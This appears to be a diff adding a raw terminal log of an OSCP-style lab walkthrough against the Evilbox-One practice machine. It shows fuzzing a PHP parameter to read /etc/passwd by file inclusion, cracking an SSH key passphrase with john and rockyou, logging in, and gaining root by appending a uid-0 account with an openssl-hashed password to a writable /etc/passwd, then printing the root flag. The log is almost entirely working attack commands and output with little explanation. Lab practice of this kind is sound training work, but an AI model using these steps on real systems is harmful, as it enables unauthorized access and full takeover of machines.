@@ -1,0 +1,117 @@
+Hello H4x0r
+
+
+
+                                                                                                          
+┌──(kali㉿kali)-[~/oscp/Evilbox-One]
+└─$ ffuf -u "http://192.168.56.116/secret/evil.php?FUZZ=/etc/passwd" -w "/usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt" -c -r -fs 0
+
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://192.168.56.116/secret/evil.php?FUZZ=/etc/passwd
+ :: Wordlist         : FUZZ: /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+ :: Follow redirects : true
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response size: 0
+________________________________________________
+
+command                 [Status: 200, Size: 1398, Words: 13, Lines: 27, Duration: 4ms]
+:: Progress: [220560/220560] :: Job [1/1] :: 4651 req/sec :: Duration: [0:00:49] :: Errors: 0 ::
+                                                                                                          
+┌──(kali㉿kali)-[~/oscp/Evilbox-One]
+
+//SECOND USING wfuzz
+
+┌──(kali㉿kali)-[~/oscp/Evilbox-One]
+└─$ wfuzz -c -u "http://192.168.56.116/secret/evil.php?FUZZ=/etc/passwd" -w "/usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt" --hw 0        
+
+ /usr/lib/python3/dist-packages/wfuzz/__init__.py:34: UserWarning:Pycurl is not compiled against Openssl. Wfuzz might not work correctly when fuzzing SSL sites. Check Wfuzz's documentation for more information.
+********************************************************
+* Wfuzz 3.1.0 - The Web Fuzzer                         *
+********************************************************
+
+Target: http://192.168.56.116/secret/evil.php?FUZZ=/etc/passwd
+Total requests: 220560
+
+=====================================================================
+ID           Response   Lines    Word       Chars       Payload                                  
+=====================================================================
+
+000013351:   200        26 L     38 W       1398 Ch     "command"                                
+
+Total time: 123.1373
+Processed Requests: 220560
+Filtered Requests: 220559
+Requests/sec.: 1791.170
+
+                                                                                                          
+┌──(kali㉿kali)-[~/oscp/Evilbox-One]
+└─$ ssh -i id_rsa mowree@192.168.56.116
+Enter passphrase for key 'id_rsa': 
+mowree@192.168.56.116's password: 
+Permission denied, please try again.
+mowree@192.168.56.116's password: 
+^C
+                                                                                                          
+┌──(kali㉿kali)-[~/oscp/Evilbox-One]
+└─$ 
+                                                                                                          
+┌──(kali㉿kali)-[~/oscp/Evilbox-One]
+└─$ ssh2john id_rsa > id_rsa_hash.txt  
+                                                                                                          
+┌──(kali㉿kali)-[~/oscp/Evilbox-One]
+└─$ john id_rsa_hash.txt --wordlist=/usr/share/wordlists/rockyou.txt 
+Using default input encoding: UTF-8
+Loaded 1 password hash (SSH, SSH private key [RSA/DSA/EC/OPENSSH 32/64])
+Cost 1 (KDF/cipher [0=MD5/AES 1=MD5/3DES 2=Bcrypt/AES]) is 1 for all loaded hashes
+Cost 2 (iteration count) is 2 for all loaded hashes
+Will run 2 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+unicorn          (id_rsa)     
+1g 0:00:00:00 DONE (2025-08-22 13:13) 100.0g/s 124800p/s 124800c/s 124800C/s pedro..shirley
+Use the "--show" option to display all of the cracked passwords reliably
+Session completed. 
+                                                                                                          
+┌──(kali㉿kali)-[~/oscp/Evilbox-One]
+└─$ ssh -i id_rsa mowree@192.168.56.116
+Enter passphrase for key 'id_rsa': 
+Linux EvilBoxOne 4.19.0-17-amd64 #1 SMP Debian 4.19.194-3 (2021-07-18) x86_64
+mowree@EvilBoxOne:~$ cat /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+.
+.
+.
+.
+mowree:x:1000:1000:mowree,,,:/home/mowree:/bin/bash
+systemd-coredump:x:999:999:systemd Core Dumper:/:/usr/sbin/nologin
+
+add below to /etc/passwd as new user with openssl encrypt password
+
+techuser:$(openssl passwd -6 -salt tech password ):0:0:techuser:/root:/bin/bash
+
+mowree@EvilBoxOne:~$ echo "techuser:$(openssl passwd -6 -salt tech password ):0:0:techuser:/root:/bin/bash" >> /etc/passwd
+mowree@EvilBoxOne:~$ su techuser
+Contraseña: 
+root@EvilBoxOne:
+
+root@EvilBoxOne:/home/mowree# cd /root
+root@EvilBoxOne:~# ls
+root.txt
+root@EvilBoxOne:~# cat root.txt
+36QtXfdJWvdC0VavlPIApUbDlqTsBM
+root@EvilBoxOne:~# 
+
+
